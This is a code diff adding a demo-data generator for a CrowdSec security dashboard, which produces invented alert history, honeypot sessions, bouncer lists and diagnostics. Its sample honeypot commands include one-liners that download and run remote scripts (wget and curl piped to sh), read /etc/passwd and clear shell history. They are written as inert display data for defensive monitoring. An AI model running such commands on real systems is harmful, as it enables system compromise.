@@ -1,0 +1,181 @@
+import { config } from "./config.js";
+import { recordHistory } from "./history.js";
+import { seedHoneypotEvents } from "./honeypotLogs.js";
+
+// Sample data for the public demo (DEMO_MODE=true). Everything here is invented:
+// addresses come from the benchmark and documentation ranges (198.18.0.0/15,
+// 198.51.100.0/24, 203.0.113.0/24), names are made up. The generator is seeded
+// by the calendar date, so a restart yields the same data and never duplicates it.
+const DAY_MS = 24 * 60 * 60 * 1000;
+
+function hashSeed(text) {
+  let hash = 2166136261;
+  for (const char of String(text)) hash = Math.imul(hash ^ char.charCodeAt(0), 16777619);
+  return hash >>> 0;
+}
+
+// mulberry32: small seeded random generator.
+export function seededRandom(seed) {
+  let state = hashSeed(seed);
+  return () => {
+    state = (state + 0x6d2b79f5) >>> 0;
+    let value = state;
+    value = Math.imul(value ^ (value >>> 15), value | 1);
+    value ^= value + Math.imul(value ^ (value >>> 7), value | 61);
+    return ((value ^ (value >>> 14)) >>> 0) / 4294967296;
+  };
+}
+
+const pick = (random, list) => list[Math.floor(random() * list.length)];
+const dateKey = (ms) => new Date(ms).toISOString().slice(0, 10);
+
+const COUNTRIES = ["CN", "RU", "US", "NL", "DE", "BR", "IN", "VN", "FR", "GB", "KR", "ID"];
+const PROVIDERS = ["Example Hosting AS64500", "Sample Cloud AS64501", "Demo Telecom AS64502", "Test Networks AS64503", "Placeholder ISP AS64504"];
+const SCENARIOS = ["crowdsecurity/ssh-bf", "crowdsecurity/http-probing", "crowdsecurity/http-crawl-non_statics", "crowdsecurity/http-sensitive-files", "crowdsecurity/http-bad-user-agent", "crowdsecurity/http-cve-probing", "crowdsecurity/port-scan"];
+
+function demoIp(index) {
+  return `198.18.${(index * 7) % 250}.${(index * 13 + 5) % 250}`;
+}
+
+// ~60 days of alert history (so the trends can compare 30 days with the 30 before) with a slow upward trend and a few new sources and scenarios in the last days.
+export function buildDemoHistory(now = Date.now(), days = 60) {
+  const alerts = [];
+  for (let offset = days - 1; offset >= 0; offset -= 1) {
+    const day = dateKey(now - offset * DAY_MS);
+    const random = seededRandom(`history-${day}`);
+    const perDay = Math.round(14 + (days - offset) * 0.6 + random() * 10);
+    for (let n = 0; n < perDay; n += 1) {
+      // The pool of sources grows over the month, so "new in this period" has something to show.
+      const pool = 60 + (days - offset) * 4;
+      const ipIndex = Math.floor(random() * pool);
+      const scenario = offset < 5 && random() < 0.15 ? "crowdsecurity/http-cve-probing" : pick(random, SCENARIOS.slice(0, 5));
+      const at = new Date(`${day}T00:00:00Z`).getTime() + Math.floor(random() * DAY_MS);
+      if (at > now) continue;
+      alerts.push({
+        id: `demo-history-${day}-${n}`,
+        ip: demoIp(ipIndex),
+        createdAt: new Date(at).toISOString(),
+        scenario,
+        country: COUNTRIES[ipIndex % COUNTRIES.length],
+        asName: PROVIDERS[ipIndex % PROVIDERS.length],
+        count: 1 + Math.floor(random() * 12)
+      });
+    }
+  }
+  return alerts;
+}
+
+const SSH_CLIENTS = ["SSH-2.0-libssh_0.9.6", "SSH-2.0-Go", "SSH-2.0-paramiko_3.4.0", "SSH-2.0-OpenSSH_8.9", "SSH-2.0-PuTTY_Release_0.80"];
+const USERNAMES = ["root", "admin", "ubuntu", "pi", "user", "oracle", "test", "postgres"];
+const PASSWORDS = ["123456", "admin", "password", "root", "12345678", "toor", "qwerty", "raspberry", "changeme", "P@ssw0rd"];
+const COMMAND_SETS = [
+  ["uname -a", "cat /proc/cpuinfo", "free -m"],
+  ["cd /tmp; wget http://203.0.113.80/bot.sh; chmod +x bot.sh; ./bot.sh", "rm -f bot.sh"],
+  ["ls -la /", "whoami", "cat /etc/passwd"],
+  ["curl -s http://198.51.100.77/x.sh | sh", "history -c"],
+  ["crontab -l", "ps aux | grep -i miner"]
+];
+
+// About two weeks of Cowrie-style honeypot events (logins, commands, downloads).
+export function buildDemoHoneypot(now = Date.now(), days = 14) {
+  const rows = [];
+  for (let offset = days - 1; offset >= 0; offset -= 1) {
+    const day = dateKey(now - offset * DAY_MS);
+    const random = seededRandom(`honeypot-${day}`);
+    const sessions = 3 + Math.floor(random() * 5);
+    for (let s = 0; s < sessions; s += 1) {
+      const ipIndex = Math.floor(random() * 90);
+      const ip = demoIp(ipIndex);
+      const country = COUNTRIES[ipIndex % COUNTRIES.length];
+      const protocol = random() < 0.8 ? "ssh" : "telnet";
+      const session = `demo-${day}-${s}`;
+      let at = new Date(`${day}T00:00:00Z`).getTime() + Math.floor(random() * (DAY_MS - 600000));
+      const row = (kind, fields = {}) => {
+        at += 1000 + Math.floor(random() * 4000);
+        rows.push({ key: `${session}-${rows.length}`, tsMs: at, session, ip, country, kind, success: 0, username: "", password: "", text: "", protocol, duration: 0, ...fields });
+      };
+      if (protocol === "ssh") row("client", { text: pick(random, SSH_CLIENTS) });
+      const attempts = 1 + Math.floor(random() * 4);
+      const succeeds = random() < 0.45;
+      for (let attempt = 0; attempt < attempts; attempt += 1) {
+        const ok = succeeds && attempt === attempts - 1;
+        row("login", { success: ok ? 1 : 0, username: pick(random, USERNAMES), password: pick(random, PASSWORDS) });
+      }
+      if (succeeds) {
+        const commands = pick(random, COMMAND_SETS);
+        for (const command of commands) row("command", { text: command });
+        const download = commands.find((command) => /wget|curl/.test(command))?.match(/https?:\/\/\S+/)?.[0];
+        if (download) row("download", { text: download.replace(/[;|].*$/, "") });
+      }
+      row("closed", { duration: Math.round((at - (new Date(`${day}T00:00:00Z`).getTime())) % 240000) / 1000 + 4 });
+    }
+  }
+  // Today's sessions must not lie in the future.
+  return rows.filter((row) => row.tsMs <= now);
+}
+
+export async function seedDemoData(now = Date.now()) {
+  if (!config.demoMode) return;
+  await recordHistory(buildDemoHistory(now));
+  await seedHoneypotEvents(buildDemoHoneypot(now));
+}
+
+// Bouncer list in the shape of `cscli bouncers list -o json`; one is stale on purpose.
+export function demoBouncerPayload(now = Date.now()) {
+  const ago = (minutes) => new Date(now - minutes * 60 * 1000).toISOString();
+  return [
+    { name: "firewall-bouncer", type: "crowdsec-firewall-bouncer", version: "v0.0.31", ip_address: "192.0.2.20", last_pull: ago(1), valid: true },
+    { name: "nginx-bouncer", type: "crowdsec-nginx-bouncer", version: "v1.0.8", ip_address: "192.0.2.21", last_pull: ago(3), valid: true },
+    { name: "old-test-bouncer", type: "crowdsec-custom-bouncer", version: "v0.0.2", ip_address: "192.0.2.99", last_pull: ago(60 * 26), valid: true },
+    { name: "crowdsec-map", type: "crowdsec-map", version: "", ip_address: "192.0.2.30", last_pull: ago(120), valid: true }
+  ];
+}
+
+// Diagnostics as they could look on a healthy example setup. Marked as demo values.
+export function demoDiagnostics(version = "") {
+  const checks = [
+    ["version", "Version and runtime", "info", `v${version || "demo"}, demo mode (no CrowdSec connection)`],
+    ["lapi", "CrowdSec LAPI reachable", "ok", "Example: lapi.example answered (HTTP 200)"],
+    ["watcher", "LAPI login (alerts)", "ok", "Example: watcher login accepted."],
+    ["apiKey", "LAPI API key (decisions)", "ok", "Example: API key accepted."],
+    ["docker", "Docker socket and CrowdSec container", "ok", "Example: container crowdsec reachable (simulated in the demo)."],
+    ["bouncers", "Bouncers pulling decisions", "warn", "Example: 1 of 3 bouncers has not pulled for a day (old-test-bouncer)."],
+    ["honeypot", "Honeypot agent reporting", "ok", "Example: the honeypot agent reported a minute ago."],
+    ["logs", "Log files (Investigation)", "info", "Example: no log files in the demo."],
+    ["data", "Data folder writable", "ok", "Example: data folder writable."],
+    ["auth", "Login and actions", "info", "Demo: no login. Delete and allowlist actions are only simulated in your browser."],
+    ["settings", "App settings (env file)", "info", "Demo: settings are not kept."],
+    ["banNotify", "Ban notifications", "info", "Demo: ban notifications are off."],
+    ["mcp", "AI access (MCP)", "info", "Demo: example tokens and audit log, nothing is connected."],
+    ["asn", "ASN lookup (DNS)", "info", "Demo: addresses are examples, no DNS lookup."]
+  ].map(([id, label, status, detail]) => ({ id, label, status, detail }));
+  const count = (status) => checks.filter((item) => item.status === status).length;
+  return { generatedAt: new Date().toISOString(), version, summary: { ok: count("ok"), warn: count("warn"), fail: count("fail"), info: count("info") }, checks };
+}
+
+// Sample state of Settings > AI access. Read-only: tokens and switches do nothing in the demo.
+export function demoMcpStatus(writeTools = [], now = Date.now()) {
+  const ago = (hours) => new Date(now - hours * 60 * 60 * 1000).toISOString();
+  return {
+    enabled: true,
+    loginMissing: false,
+    demoMode: true,
+    maxTokens: 10,
+    write: { enabled: false, tools: Object.fromEntries(writeTools.map((tool) => [tool, false])) },
+    writeTools,
+    actionsEnabled: true,
+    crowdsecContainer: true,
+    settings: [],
+    tokens: [
+      { id: "demo-token-1", name: "Claude on my phone", level: "read", createdAt: ago(24 * 9), lastUsedAt: ago(3), oauth: true },
+      { id: "demo-token-2", name: "Claude Desktop", level: "read", createdAt: ago(24 * 12), lastUsedAt: ago(30) }
+    ],
+    audit: [
+      { at: ago(3), token: "Claude on my phone", tool: "get_stats", args: {}, ok: true },
+      { at: ago(3.1), token: "Claude on my phone", tool: "get_decisions", args: { origin: "honeypot", limit: 5 }, ok: true },
+      { at: ago(30), token: "Claude Desktop", tool: "get_ip_info", args: { ip: "198.18.7.18" }, ok: true },
+      { at: ago(30.2), token: "Claude Desktop", tool: "run_diagnostics", args: {}, ok: true },
+      { at: ago(31), token: "Claude Desktop", tool: "ban_ip", args: { ip: "198.18.14.31", duration: "1h" }, ok: false, error: "Actions are switched off" }
+    ]
+  };
+}
